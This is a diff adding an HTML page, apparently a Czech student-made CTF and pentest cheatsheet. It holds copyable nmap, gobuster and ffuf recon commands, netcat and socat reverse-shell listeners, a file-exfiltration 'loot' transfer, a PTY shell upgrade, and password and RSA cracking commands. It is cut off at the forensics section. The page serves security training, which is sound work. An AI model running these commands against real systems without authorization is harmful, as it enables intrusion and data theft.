@@ -1,0 +1,866 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>ARSENAL — CTF &amp; Pentest Cheatsheet</title>
+<meta name="description" content="A fast, offline, click-to-copy cheatsheet of the nmap, netcat, crypto, forensics, reverse-engineering, pwn and OSINT commands you keep googling during CTF labs.">
+<meta name="color-scheme" content="dark">
+<meta name="theme-color" content="#0a0a0b">
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Space+Grotesk:wght@400;500;600;700&family=JetBrains+Mono:wght@400;500;700&display=swap" rel="stylesheet">
+<style>
+:root{
+  --bg:#0a0a0b;
+  --bg-2:#0e0e10;
+  --panel:#121215;
+  --panel-2:#161619;
+  --line:#232327;
+  --line-2:#2c2c32;
+  --txt:#eaeaec;
+  --txt-2:#a2a2aa;
+  --txt-3:#6c6c76;
+  --accent:#7ef7a6;
+  --accent-dim:#3ecf78;
+  --accent-glow:rgba(126,247,166,.14);
+  --danger:#ff6b6b;
+  --amber:#ffd479;
+  --radius:14px;
+  --mono:'JetBrains Mono',ui-monospace,SFMono-Regular,Menlo,Consolas,monospace;
+  --disp:'Space Grotesk',-apple-system,BlinkMacSystemFont,'Segoe UI',sans-serif;
+  --body:-apple-system,BlinkMacSystemFont,'Segoe UI',Roboto,Helvetica,Arial,sans-serif;
+}
+*{box-sizing:border-box;margin:0;padding:0}
+html{scroll-behavior:smooth}
+body{
+  background:var(--bg);color:var(--txt);font-family:var(--body);
+  line-height:1.55;-webkit-font-smoothing:antialiased;overflow-x:hidden;
+}
+body::before{
+  content:"";position:fixed;inset:0;z-index:0;pointer-events:none;
+  background:
+    radial-gradient(900px 500px at 80% -5%, rgba(126,247,166,.06), transparent 60%),
+    radial-gradient(700px 500px at 0% 15%, rgba(80,120,255,.045), transparent 55%);
+}
+/* faint grid */
+body::after{
+  content:"";position:fixed;inset:0;z-index:0;pointer-events:none;opacity:.35;
+  background-image:linear-gradient(var(--line) 1px,transparent 1px),linear-gradient(90deg,var(--line) 1px,transparent 1px);
+  background-size:64px 64px;
+  -webkit-mask-image:radial-gradient(circle at 50% 0%,#000,transparent 75%);
+  mask-image:radial-gradient(circle at 50% 0%,#000,transparent 75%);
+}
+a{color:inherit;text-decoration:none}
+::selection{background:var(--accent);color:#04120a}
+.wrap{max-width:1180px;margin:0 auto;padding:0 24px;position:relative;z-index:1}
+
+/* ---------- NAV ---------- */
+nav{position:fixed;top:0;left:0;right:0;z-index:50;transition:all .35s ease;
+  border-bottom:1px solid transparent;backdrop-filter:blur(0px)}
+nav.scrolled{background:rgba(10,10,11,.72);backdrop-filter:blur(14px);border-bottom:1px solid var(--line)}
+.nav-in{display:flex;align-items:center;justify-content:space-between;height:64px}
+.brand{font-family:var(--mono);font-weight:700;letter-spacing:.02em;font-size:15px;display:flex;align-items:center;gap:9px}
+.brand b{color:var(--accent)}
+.brand .dot{width:8px;height:8px;border-radius:50%;background:var(--accent);box-shadow:0 0 12px var(--accent);animation:pulse 2.4s infinite}
+@keyframes pulse{0%,100%{opacity:1}50%{opacity:.35}}
+.nav-links{display:flex;gap:26px;align-items:center;font-size:13px;color:var(--txt-2);font-family:var(--mono)}
+.nav-links a{transition:color .2s}
+.nav-links a:hover{color:var(--accent)}
+.nav-gh{border:1px solid var(--line-2);padding:7px 14px;border-radius:9px;color:var(--txt);transition:all .2s}
+.nav-gh:hover{border-color:var(--accent);color:var(--accent)}
+@media(max-width:820px){.nav-links a.hide-sm{display:none}}
+
+/* ---------- HERO ---------- */
+header{min-height:100vh;display:flex;flex-direction:column;justify-content:center;position:relative;padding:120px 0 60px}
+.kicker{font-family:var(--mono);font-size:13px;letter-spacing:.28em;color:var(--accent);text-transform:uppercase;margin-bottom:26px;display:flex;align-items:center;gap:12px}
+.kicker .ln{height:1px;width:44px;background:var(--accent);opacity:.5}
+h1.hero{font-family:var(--disp);font-weight:700;line-height:.92;letter-spacing:-.02em;
+  font-size:clamp(56px,13vw,168px);text-transform:uppercase}
+h1.hero .l2{color:var(--txt-3);-webkit-text-stroke:1px var(--line-2);color:transparent;-webkit-text-stroke-color:#3a3a42}
+.hero-sub{max-width:560px;color:var(--txt-2);font-size:clamp(15px,2vw,18px);margin-top:32px}
+.hero-sub b{color:var(--txt)}
+.hero-cta{display:flex;gap:14px;flex-wrap:wrap;margin-top:38px}
+.btn{font-family:var(--mono);font-size:14px;padding:14px 22px;border-radius:11px;cursor:pointer;transition:all .22s;border:1px solid var(--line-2);background:var(--panel);color:var(--txt);display:inline-flex;align-items:center;gap:9px}
+.btn:hover{transform:translateY(-2px);border-color:var(--line-2)}
+.btn.primary{background:var(--accent);color:#04120a;border-color:var(--accent);font-weight:700}
+.btn.primary:hover{box-shadow:0 10px 34px -8px var(--accent-glow),0 0 0 1px var(--accent)}
+/* scattered plus accents */
+.plus{position:absolute;color:var(--accent-dim);opacity:.5;font-family:var(--mono);font-weight:400;user-select:none;pointer-events:none;animation:float 7s ease-in-out infinite}
+@keyframes float{0%,100%{transform:translateY(0) rotate(0)}50%{transform:translateY(-14px) rotate(90deg)}}
+.scroll-hint{position:absolute;bottom:30px;left:50%;transform:translateX(-50%);font-family:var(--mono);font-size:11px;letter-spacing:.2em;color:var(--txt-3);text-transform:uppercase;display:flex;flex-direction:column;align-items:center;gap:10px}
+.scroll-hint .bar{width:1px;height:40px;background:linear-gradient(var(--accent),transparent);animation:drop 1.8s ease-in-out infinite}
+@keyframes drop{0%{transform:scaleY(0);transform-origin:top}50%{transform:scaleY(1);transform-origin:top}50.1%{transform-origin:bottom}100%{transform:scaleY(0);transform-origin:bottom}}
+
+/* stats */
+.stats{display:grid;grid-template-columns:repeat(4,1fr);gap:1px;background:var(--line);border:1px solid var(--line);border-radius:var(--radius);overflow:hidden;margin-top:60px}
+.stat{background:var(--bg-2);padding:26px 22px}
+.stat .n{font-family:var(--disp);font-weight:700;font-size:clamp(30px,4vw,44px);color:var(--accent);line-height:1}
+.stat .l{font-family:var(--mono);font-size:11px;letter-spacing:.16em;text-transform:uppercase;color:var(--txt-3);margin-top:10px}
+@media(max-width:720px){.stats{grid-template-columns:repeat(2,1fr)}}
+
+/* ---------- TIPS (pop-up cards) ---------- */
+.tips-sec{padding:90px 0 40px;position:relative}
+.sec-tag{font-family:var(--mono);font-size:12px;letter-spacing:.24em;text-transform:uppercase;color:var(--accent);margin-bottom:16px;display:flex;align-items:center;gap:10px}
+.sec-tag::before{content:"";width:26px;height:1px;background:var(--accent)}
+.tips-head{font-family:var(--disp);font-weight:600;font-size:clamp(26px,4vw,40px);letter-spacing:-.01em;max-width:640px;margin-bottom:44px}
+.tips-grid{display:grid;grid-template-columns:repeat(3,1fr);gap:18px}
+@media(max-width:900px){.tips-grid{grid-template-columns:repeat(2,1fr)}}
+@media(max-width:600px){.tips-grid{grid-template-columns:1fr}}
+.tip{position:relative;background:linear-gradient(180deg,var(--panel-2),var(--panel));border:1px solid var(--line);border-radius:var(--radius);padding:24px 22px 22px;overflow:hidden;transition:transform .3s,border-color .3s}
+.tip:hover{transform:translateY(-4px);border-color:var(--line-2)}
+.tip .tnum{font-family:var(--mono);font-size:11px;color:var(--accent);letter-spacing:.1em}
+.tip .tt{font-family:var(--disp);font-weight:600;font-size:18px;margin:12px 0 8px}
+.tip p{color:var(--txt-2);font-size:14px}
+.tip code{font-family:var(--mono);background:#000;color:var(--accent);padding:2px 6px;border-radius:5px;font-size:12.5px;border:1px solid var(--line)}
+.tip .glow{position:absolute;top:-40%;right:-30%;width:200px;height:200px;background:radial-gradient(circle,var(--accent-glow),transparent 70%);opacity:0;transition:opacity .4s}
+.tip:hover .glow{opacity:1}
+
+/* ---------- TOOLBAR (search + filters) ---------- */
+.toolbar{position:sticky;top:64px;z-index:40;padding:18px 0;background:linear-gradient(var(--bg) 70%,transparent);margin-bottom:10px}
+.search-box{position:relative;display:flex;align-items:center}
+.search-box svg{position:absolute;left:18px;width:18px;height:18px;stroke:var(--txt-3)}
+#search{width:100%;font-family:var(--mono);font-size:15px;background:var(--panel);border:1px solid var(--line-2);color:var(--txt);
+  padding:16px 18px 16px 48px;border-radius:12px;outline:none;transition:border-color .2s,box-shadow .2s}
+#search:focus{border-color:var(--accent);box-shadow:0 0 0 3px var(--accent-glow)}
+#search::placeholder{color:var(--txt-3)}
+.search-kbd{position:absolute;right:16px;font-family:var(--mono);font-size:11px;color:var(--txt-3);border:1px solid var(--line-2);border-radius:6px;padding:3px 8px}
+.chips{display:flex;gap:9px;flex-wrap:wrap;margin-top:14px}
+.chip{font-family:var(--mono);font-size:12.5px;padding:8px 15px;border-radius:20px;border:1px solid var(--line-2);color:var(--txt-2);cursor:pointer;transition:all .18s;background:var(--panel);white-space:nowrap}
+.chip:hover{border-color:var(--txt-3);color:var(--txt)}
+.chip.active{background:var(--accent);color:#04120a;border-color:var(--accent);font-weight:700}
+.chip .c{opacity:.6;margin-left:6px}
+.noresult{display:none;text-align:center;padding:80px 0;font-family:var(--mono);color:var(--txt-3)}
+.noresult b{color:var(--txt);display:block;font-size:18px;margin-bottom:8px}
+
+/* ---------- CATEGORIES ---------- */
+.cat{padding:64px 0 20px;border-top:1px solid var(--line);scroll-margin-top:150px}
+.cat:first-of-type{border-top:none}
+.cat-head{display:flex;align-items:flex-start;gap:24px;margin-bottom:36px}
+.cat-num{font-family:var(--disp);font-weight:700;font-size:clamp(40px,7vw,84px);line-height:.8;color:transparent;-webkit-text-stroke:1.4px var(--line-2);letter-spacing:-.02em}
+.cat-meta{padding-top:6px}
+.cat-title{font-family:var(--disp);font-weight:700;font-size:clamp(24px,4vw,38px);letter-spacing:-.01em;text-transform:uppercase}
+.cat-desc{color:var(--txt-2);font-size:14.5px;max-width:640px;margin-top:8px}
+.group{margin-bottom:30px}
+.group-label{font-family:var(--mono);font-size:12px;letter-spacing:.14em;text-transform:uppercase;color:var(--accent);margin-bottom:14px;display:flex;align-items:center;gap:10px}
+.group-label::after{content:"";flex:1;height:1px;background:var(--line)}
+.cards{display:grid;grid-template-columns:repeat(2,1fr);gap:14px}
+@media(max-width:820px){.cards{grid-template-columns:1fr}}
+
+/* ---------- TABS (per-section windows) ---------- */
+.tabwrap{display:grid;grid-template-columns:230px 1fr;gap:30px;align-items:start}
+@media(max-width:820px){.tabwrap{grid-template-columns:1fr;gap:16px}}
+.tablist{position:sticky;top:200px;display:flex;flex-direction:column;gap:4px}
+@media(max-width:820px){.tablist{position:static;flex-direction:row;overflow-x:auto;gap:8px;padding-bottom:6px;-webkit-overflow-scrolling:touch;scrollbar-width:none}.tablist::-webkit-scrollbar{display:none}}
+.tabbtn{font-family:var(--mono);font-size:13px;text-align:left;color:var(--txt-2);background:transparent;border:1px solid transparent;border-radius:10px;padding:11px 13px;cursor:pointer;transition:color .25s,background .25s,border-color .25s;display:flex;align-items:center;gap:10px;white-space:nowrap;position:relative}
+.tabbtn:hover{color:var(--txt);background:var(--panel)}
+.tabbtn .idx{font-size:11px;color:var(--txt-3);transition:color .25s;font-variant-numeric:tabular-nums}
+.tabbtn .lab{overflow:hidden;text-overflow:ellipsis}
+.tabbtn .cnt{margin-left:auto;font-size:10.5px;color:var(--txt-3);border:1px solid var(--line);border-radius:20px;padding:1px 8px;transition:all .25s}
+.tabbtn.active{color:var(--accent);background:var(--panel);border-color:var(--line-2)}
+.tabbtn.active .idx{color:var(--accent)}
+.tabbtn.active .cnt{color:var(--accent);border-color:var(--accent-dim)}
+.tabbtn.active::before{content:"";position:absolute;left:-1px;top:50%;transform:translateY(-50%);width:2px;height:58%;background:var(--accent);border-radius:2px;box-shadow:0 0 10px var(--accent);animation:tabbar .35s cubic-bezier(.2,.7,.2,1)}
+@keyframes tabbar{from{height:0;opacity:0}to{height:58%;opacity:1}}
+@media(max-width:820px){.tabbtn.active::before{display:none}}
+.tabpanels{position:relative;min-height:140px}
+.tabpanel{display:none}
+.tabpanel.active{display:block}
+.plabel{display:none;font-family:var(--mono);font-size:12px;letter-spacing:.14em;text-transform:uppercase;color:var(--accent);margin-bottom:14px;align-items:center;gap:10px}
+.plabel::after{content:"";flex:1;height:1px;background:var(--line)}
+/* clean staggered card entrance when a tab is shown */
+@keyframes cardIn{from{opacity:0;transform:translateY(24px) scale(.985)}to{opacity:1;transform:none}}
+.tabpanel.animate .card{opacity:0;animation:cardIn .5s cubic-bezier(.2,.7,.2,1) forwards;animation-delay:calc(var(--i,0) * 55ms)}
+/* search mode: flatten tabs, reveal everything */
+body.searching .tablist{display:none}
+body.searching .tabwrap{grid-template-columns:1fr}
+body.searching .tabpanel{display:block;margin-bottom:26px}
+body.searching .tabpanel .plabel{display:flex}
+.hide{display:none !important}
+
+.card{position:relative;background:var(--panel);border:1px solid var(--line);border-radius:12px;padding:18px 18px 16px;cursor:pointer;transition:border-color .2s,transform .2s,background .2s;overflow:hidden}
+.card::before{content:"";position:absolute;inset:0;border-radius:12px;opacity:0;transition:opacity .25s;pointer-events:none;
+  background:radial-gradient(280px circle at var(--mx,50%) var(--my,0%),var(--accent-glow),transparent 60%)}
+.card:hover::before{opacity:1}
+.card:hover{border-color:var(--line-2);transform:translateY(-2px)}
+.card:active{transform:translateY(0) scale(.995)}
+.card.copied{border-color:var(--accent)}
+.card-top{display:flex;justify-content:space-between;align-items:flex-start;gap:12px;margin-bottom:10px}
+.card-name{font-family:var(--disp);font-weight:600;font-size:14.5px;color:var(--txt)}
+.copy-ic{font-family:var(--mono);font-size:11px;color:var(--txt-3);display:flex;align-items:center;gap:6px;flex-shrink:0;transition:color .2s;text-transform:uppercase;letter-spacing:.08em}
+.card:hover .copy-ic{color:var(--accent)}
+.card.copied .copy-ic{color:var(--accent)}
+.cmd{font-family:var(--mono);font-size:13px;line-height:1.6;color:var(--accent);background:#000;border:1px solid var(--line);border-radius:8px;padding:11px 13px;overflow-x:auto;white-space:pre;word-break:normal}
+.cmd::-webkit-scrollbar{height:6px}
+.cmd::-webkit-scrollbar-thumb{background:var(--line-2);border-radius:3px}
+.card-desc{color:var(--txt-2);font-size:13px;margin-top:10px}
+.card-desc mark{background:transparent;color:var(--accent);font-weight:600}
+.card-name mark{background:var(--accent);color:#04120a;border-radius:3px;padding:0 2px}
+.tags{display:flex;gap:6px;flex-wrap:wrap;margin-top:11px}
+.tag{font-family:var(--mono);font-size:10.5px;color:var(--txt-3);border:1px solid var(--line);border-radius:5px;padding:2px 7px;letter-spacing:.04em}
+.card.res .cmd{color:var(--amber)}
+.card.res .cmd a{color:var(--amber);text-decoration:underline;text-underline-offset:2px}
+
+/* reference tables */
+.tbl-wrap{overflow-x:auto;border:1px solid var(--line);border-radius:12px;background:var(--panel)}
+table{width:100%;border-collapse:collapse;font-family:var(--mono);font-size:13px;min-width:520px}
+th,td{text-align:left;padding:12px 16px;border-bottom:1px solid var(--line)}
+th{color:var(--accent);font-weight:500;font-size:11.5px;letter-spacing:.1em;text-transform:uppercase;background:var(--bg-2)}
+tr:last-child td{border-bottom:none}
+td:first-child{color:var(--txt)}
+td.mono-accent{color:var(--accent)}
+tbody tr{transition:background .15s}
+tbody tr:hover{background:var(--panel-2)}
+
+/* reveal — reversible (removing .in animates back out on scroll up) */
+.reveal{opacity:0;transform:translateY(28px);transition:opacity .7s cubic-bezier(.2,.7,.2,1),transform .7s cubic-bezier(.2,.7,.2,1)}
+.reveal.in{opacity:1;transform:none}
+/* word-by-word text reveal (mask + rise), also reversible */
+.reveal-text{}
+.reveal-text .word{display:inline-block;overflow:hidden;vertical-align:top;padding-bottom:.06em}
+.reveal-text .word > span{display:inline-block;transform:translateY(115%);opacity:0;
+  transition:transform .62s cubic-bezier(.2,.7,.2,1),opacity .5s ease}
+.reveal-text.in .word > span{transform:translateY(0);opacity:1}
+/* line reveal for paragraphs */
+.reveal-line{opacity:0;transform:translateY(16px);transition:opacity .6s ease,transform .6s cubic-bezier(.2,.7,.2,1);transition-delay:.12s}
+.reveal-line.in{opacity:1;transform:none}
+@media(prefers-reduced-motion:reduce){.reveal,.reveal-line{opacity:1;transform:none;transition:none}.reveal-text .word > span{transform:none;opacity:1}.plus,.brand .dot,.scroll-hint .bar{animation:none}}
+
+/* toast */
+#toast{position:fixed;bottom:28px;left:50%;transform:translateX(-50%) translateY(24px);z-index:99;
+  background:var(--accent);color:#04120a;font-family:var(--mono);font-weight:700;font-size:13px;
+  padding:13px 22px;border-radius:11px;opacity:0;pointer-events:none;transition:all .3s cubic-bezier(.2,.9,.3,1);
+  box-shadow:0 14px 40px -10px var(--accent-glow);display:flex;align-items:center;gap:9px;max-width:80vw}
+#toast.show{opacity:1;transform:translateX(-50%) translateY(0)}
+#toast .cmd-echo{font-weight:400;opacity:.75;white-space:nowrap;overflow:hidden;text-overflow:ellipsis;max-width:46vw}
+
+/* footer */
+footer{margin-top:90px;border-top:1px solid var(--line);padding:56px 0 60px;position:relative;z-index:1}
+.foot-grid{display:flex;justify-content:space-between;gap:30px;flex-wrap:wrap;align-items:flex-end}
+.foot-big{font-family:var(--disp);font-weight:700;font-size:clamp(30px,6vw,64px);text-transform:uppercase;letter-spacing:-.02em;line-height:.9}
+.foot-big b{color:var(--accent)}
+.foot-note{color:var(--txt-3);font-family:var(--mono);font-size:12.5px;max-width:340px;line-height:1.7}
+.foot-note a{color:var(--txt-2);border-bottom:1px solid var(--line-2)}
+.foot-note a:hover{color:var(--accent)}
+.disclaimer{margin-top:40px;color:var(--txt-3);font-size:12px;font-family:var(--mono);border:1px solid var(--line);border-radius:10px;padding:16px 18px;background:var(--panel)}
+.disclaimer b{color:var(--amber)}
+</style>
+</head>
+<body>
+
+<nav id="nav">
+  <div class="wrap nav-in">
+    <div class="brand"><span class="dot"></span>ARSENAL<b>//</b><span style="color:var(--txt-3);font-weight:400">ctf</span></div>
+    <div class="nav-links">
+      <a href="#tips" class="hide-sm">intel</a>
+      <a href="#grid" class="hide-sm">commands</a>
+      <a href="#ref" class="hide-sm">tables</a>
+      <a class="nav-gh" href="https://github.com" target="_blank" rel="noopener">GitHub ↗</a>
+    </div>
+  </div>
+</nav>
+
+<header>
+  <div class="wrap">
+    <span class="plus" style="top:16%;left:4%;font-size:20px">+</span>
+    <span class="plus" style="top:24%;right:8%;font-size:28px;animation-delay:-2s">+</span>
+    <span class="plus" style="bottom:30%;left:12%;font-size:16px;animation-delay:-4s">+</span>
+    <span class="plus" style="top:40%;right:22%;font-size:14px;animation-delay:-1s">+</span>
+    <div class="kicker"><span class="ln"></span>CTF &amp; Pentest Field Manual</div>
+    <h1 class="hero"><span data-scramble>ARSENAL</span><br><span class="l2" data-scramble>CHEATSHEET</span></h1>
+    <p class="hero-sub">Every <b>nmap</b>, <b>netcat</b>, crypto, forensics, reverse-engineering and pwn command you keep googling mid-lab — in one place. <b>Search it. Click it. It's copied.</b> Fully offline, no tracking, one HTML file.</p>
+    <div class="hero-cta">
+      <button class="btn primary" onclick="document.getElementById('search').scrollIntoView({block:'center'});document.getElementById('search').focus()">⌕ Search commands</button>
+      <a class="btn" href="#tips">First, some field intel ↓</a>
+    </div>
+    <div class="stats" id="stats">
+      <div class="stat"><div class="n" data-count="0">0</div><div class="l">Commands</div></div>
+      <div class="stat"><div class="n" data-count="7">0</div><div class="l">Categories</div></div>
+      <div class="stat"><div class="n" data-count="100" data-suffix="%">0</div><div class="l">Offline</div></div>
+      <div class="stat"><div class="n" data-count="0" data-suffix="ms">0</div><div class="l">Tracking</div></div>
+    </div>
+  </div>
+  <div class="scroll-hint"><span>scroll</span><span class="bar"></span></div>
+</header>
+
+<!-- TIPS -->
+<section class="tips-sec" id="tips">
+  <div class="wrap">
+    <div class="sec-tag reveal">Field intel</div>
+    <h2 class="tips-head reveal">Six things that save you an hour every single CTF.</h2>
+    <div class="tips-grid" id="tips-grid"></div>
+  </div>
+</section>
+
+<!-- TOOLBAR + GRID -->
+<div class="wrap" id="grid">
+  <div class="toolbar">
+    <div class="search-box">
+      <svg viewBox="0 0 24 24" fill="none" stroke-width="2" stroke-linecap="round"><circle cx="11" cy="11" r="7"></circle><path d="m21 21-4.3-4.3"></path></svg>
+      <input id="search" type="text" placeholder="Search 90+ commands — try 'reverse shell', 'nmap', 'hashcat', 'steghide'…" autocomplete="off" spellcheck="false">
+      <span class="search-kbd">/</span>
+    </div>
+    <div class="chips" id="chips"></div>
+  </div>
+  <div id="cats"></div>
+  <div class="noresult" id="noresult"><b>No matches.</b>Try a shorter query — or clear the search to browse everything.</div>
+</div>
+
+<!-- REFERENCE -->
+<div class="wrap" id="ref"></div>
+
+<footer>
+  <div class="wrap">
+    <div class="foot-grid">
+      <div class="foot-big reveal">STAY<br><b>CURIOUS.</b></div>
+      <div class="foot-note reveal">
+        Built for CTF players and the Czech security community.<br>
+        Made with ☕ around the CTF competitions at <b style="color:var(--txt-2)">SPŠ Smíchov</b>.<br><br>
+        Fork it, add your own commands, open a PR.<br>
+        <a href="https://github.com" target="_blank" rel="noopener">github.com ↗</a> · <a href="https://gtfobins.github.io" target="_blank" rel="noopener">GTFOBins</a> · <a href="https://gchq.github.io/CyberChef/" target="_blank" rel="noopener">CyberChef</a>
+      </div>
+    </div>
+    <div class="disclaimer reveal"><b>⚠ Ethics:</b> These tools and techniques are for authorized CTF challenges, your own labs, and systems you have explicit written permission to test. Unauthorized access is illegal. Hack the box, not the world.</div>
+  </div>
+</footer>
+
+<div id="toast"><span>✓ Copied</span><span class="cmd-echo"></span></div>
+
+<!-- DATA -->
+<script type="application/json" id="dataset">
+{
+ "tips":[
+  {"t":"Scan every port","body":"Flags love non-standard ports. A default nmap only hits the top 1000 — always follow up with a full sweep.","code":"nmap -p- --min-rate 5000"},
+  {"t":"grep the brace, not the word","body":"Case and wording vary, the brace rarely does. Works on strings, dumps and packets.","code":"grep -aoE '\\w+\\{.*\\}'"},
+  {"t":"Let CyberChef guess","body":"Stuck on a weird string? Paste it and drop the Magic operation on it — it auto-detects layered encodings.","code":"CyberChef → Magic"},
+  {"t":"The empty passphrase","body":"steghide with a blank password works shockingly often. Hit Enter before you brute-force with stegseek.","code":"steghide extract -sf img.jpg"},
+  {"t":"rockyou is your friend","body":"90% of crackme passwords live in one file. It ships with Kali, gzip'd.","code":"/usr/share/wordlists/rockyou.txt"},
+  {"t":"Upgrade that dumb shell","body":"Got a raw nc shell with no tab-complete? Spawn a real PTY, then background and fix the TTY.","code":"python3 -c 'import pty;pty.spawn(\"/bin/bash\")'"}
+ ],
+ "categories":[
+  {"id":"recon","num":"001","title":"Recon &amp; Networking","desc":"Map the target before you touch it. Ports, services, DNS, hidden content and packet captures.","groups":[
+    {"label":"nmap","items":[
+      {"name":"Default service scan","cmd":"nmap -sV -sC -oN scan.txt <IP>","desc":"Service versions + safe default NSE scripts, output saved. Your standard first move.","tags":["nmap","enum"]},
+      {"name":"Full TCP port sweep","cmd":"nmap -p- --min-rate 5000 -T4 <IP>","desc":"All 65535 ports, fast. Catches the service hiding on port 31337.","tags":["nmap","ports"]},
+      {"name":"Aggressive scan","cmd":"nmap -A -T4 <IP>","desc":"OS detection, versions, scripts and traceroute in one shot.","tags":["nmap"]},
+      {"name":"UDP top ports","cmd":"nmap -sU --top-ports 50 <IP>","desc":"UDP is slow but hides SNMP, DNS, TFTP. Don't skip it.","tags":["nmap","udp"]},
+      {"name":"Host discovery (ping sweep)","cmd":"nmap -sn 10.10.10.0/24","desc":"Which hosts are alive on the subnet, no port scan.","tags":["nmap","discovery"]},
+      {"name":"Run vuln scripts","cmd":"nmap --script vuln <IP>","desc":"Fires the whole NSE vuln category at the target.","tags":["nmap","nse"]},
+      {"name":"Targeted fast scan","cmd":"nmap -p 22,80,443,8080 -sV <IP>","desc":"When you already know the ports and just want versions.","tags":["nmap"]}
+    ]},
+    {"label":"netcat / socat","items":[
+      {"name":"Listener (catch a shell)","cmd":"nc -lvnp 4444","desc":"Listen verbose, no DNS, on 4444. The classic catcher.","tags":["nc","listener"]},
+      {"name":"Banner grab","cmd":"nc -nv <IP> <PORT>","desc":"Connect raw and read the service banner, or talk a protocol by hand.","tags":["nc","banner"]},
+      {"name":"Receive a file","cmd":"nc -lvnp 4444 > loot.bin","desc":"Listener side. Sender: nc <IP> 4444 < file.","tags":["nc","transfer"]},
+      {"name":"Stable socat listener","cmd":"socat -d -d TCP-LISTEN:4444,reuseaddr STDOUT","desc":"More reliable than nc for interactive shells.","tags":["socat"]},
+      {"name":"Full TTY socat listener","cmd":"socat file:`tty`,raw,echo=0 TCP-LISTEN:4444","desc":"Pairs with a socat payload for a fully interactive shell.","tags":["socat","tty"]}
+    ]},
+    {"label":"DNS enumeration","items":[
+      {"name":"Query all records","cmd":"dig <domain> ANY +noall +answer","desc":"A, MX, TXT, NS in one clean output.","tags":["dig","dns"]},
+      {"name":"Zone transfer (AXFR)","cmd":"dig axfr @<nameserver> <domain>","desc":"Misconfigured DNS = the whole zone handed to you.","tags":["dig","axfr"]},
+      {"name":"Subdomain brute (ffuf)","cmd":"ffuf -w subs.txt -u http://FUZZ.target.com","desc":"Fuzz the vhost/subdomain. Add -H 'Host: FUZZ.target.com' for vhosts.","tags":["ffuf","subdomain"]},
+      {"name":"Subdomain brute (gobuster)","cmd":"gobuster dns -d target.com -w subs.txt","desc":"DNS-mode subdomain discovery.","tags":["gobuster"]}
+    ]},
+    {"label":"Web content discovery","items":[
+      {"name":"Directory brute (gobuster)","cmd":"gobuster dir -u http://<IP> -w common.txt -x php,txt,html","desc":"Find hidden dirs and files. -x adds extensions.","tags":["gobuster","web"]},
+      {"name":"Fuzz paths (ffuf)","cmd":"ffuf -w wordlist.txt -u http://<IP>/FUZZ -mc 200,301,302","desc":"Fast fuzzer. -mc filters by status code.","tags":["ffuf","web"]},
+      {"name":"Headers + body","cmd":"curl -s -i http://<IP>","desc":"Silent, include response headers. Spot server, cookies, redirects.","tags":["curl"]}
+    ]},
+    {"label":"Packet analysis (Wireshark / tshark)","items":[
+      {"name":"HTTP requests only","cmd":"http.request","desc":"Wireshark display filter. Cut the noise to see requests.","tags":["wireshark","filter"]},
+      {"name":"Follow a TCP stream","cmd":"tcp.stream eq 0","desc":"Isolate one conversation. Right-click → Follow → TCP Stream.","tags":["wireshark"]},
+      {"name":"Search payloads for flag","cmd":"frame contains \"flag\"","desc":"Match a byte sequence anywhere in the packet.","tags":["wireshark"]},
+      {"name":"Extract fields (tshark)","cmd":"tshark -r cap.pcap -Y http -T fields -e http.host","desc":"Scriptable pcap parsing from the terminal.","tags":["tshark"]}
+    ]}
+  ]},
+  {"id":"crypto","num":"002","title":"Cryptography","desc":"Encodings, classical ciphers, XOR, hashes and RSA. Half of crypto challenges are just spotting the encoding.","groups":[
+    {"label":"Encodings","items":[
+      {"name":"Base64 decode","cmd":"echo <b64> | base64 -d","desc":"The most common wrapper in CTFs. Chain it if it decodes to more base64.","tags":["base64"]},
+      {"name":"Base32 decode","cmd":"echo <b32> | base32 -d","desc":"All caps + digits 2-7 → base32.","tags":["base32"]},
+      {"name":"Hex → ASCII","cmd":"echo <hex> | xxd -r -p","desc":"Reverse a plain hex string back to bytes.","tags":["hex","xxd"]},
+      {"name":"ROT13","cmd":"echo <text> | tr 'A-Za-z' 'N-ZA-Mn-za-m'","desc":"Letters shifted by 13. Self-inverse.","tags":["rot13"]}
+    ]},
+    {"label":"Classical ciphers","items":[
+      {"name":"Caesar / ROT brute","cmd":"CyberChef → ROT13 Brute Force","desc":"Only 25 shifts. Brute all of them and eyeball for the flag.","type":"res","tags":["caesar"]},
+      {"name":"Vigenère decode","cmd":"CyberChef → Vigenère Decode","desc":"Needs a key. Guess it, or use dcode.fr's automatic solver if unknown.","type":"res","url":"https://www.dcode.fr/vigenere-cipher","tags":["vigenere"]},
+      {"name":"XOR single byte brute","cmd":"python3 -c \"d=open('f','rb').read();[print(k,bytes(b^k for b in d)) for k in range(256)]\"","desc":"Brute every 1-byte key and print candidates.","tags":["xor"]},
+      {"name":"XOR with a key","cmd":"CyberChef → XOR (key as hex/utf8)","desc":"For multi-byte keys, CyberChef or xortool to recover key length.","type":"res","tags":["xor"]}
+    ]},
+    {"label":"Hashes","items":[
+      {"name":"Identify a hash","cmd":"hashid '<hash>'","desc":"Guess the algorithm + hashcat mode. Also: hash-identifier.","tags":["hashid"]},
+      {"name":"Crack with John","cmd":"john --wordlist=rockyou.txt hash.txt","desc":"Auto-detects most formats. Force with --format=raw-md5.","tags":["john"]},
+      {"name":"Crack with hashcat (MD5)","cmd":"hashcat -m 0 -a 0 hash.txt rockyou.txt","desc":"-m sets the mode (see the hash table below), -a 0 = wordlist.","tags":["hashcat"]},
+      {"name":"Crack a zip password","cmd":"zip2john file.zip > h.txt && john h.txt","desc":"Also rar2john, ssh2john, pdf2john for other formats.","tags":["john","zip"]}
+    ]},
+    {"label":"RSA","items":[
+      {"name":"Auto-attack a weak key","cmd":"python3 RsaCtfTool.py --publickey key.pub --uncipher cipher.txt","desc":"Tries factordb, small-e, Wiener, common-modulus and more automatically.","tags":["rsa"]},
+      {"name":"Factor a small modulus","cmd":"python3 -c \"from sympy import factorint;print(factorint(<N>))\"","desc":"If N is small or on factordb, you own the private key.","tags":["rsa","factor"]},
+      {"name":"CyberChef — the universal knife","cmd":"gchq.github.io/CyberChef","desc":"Magic op, RSA, XOR, every encoding. Bookmark it, live in it.","type":"res","url":"https://gchq.github.io/CyberChef/","tags":["cyberchef"]}
+    ]}
+  ]},
+  {"id":"forensics","num":"003","title":"Forensics","desc":"Files hiding inside files. Metadata, steganography, carving and memory dumps.","groups":[
+    {"label":"First look","items":[
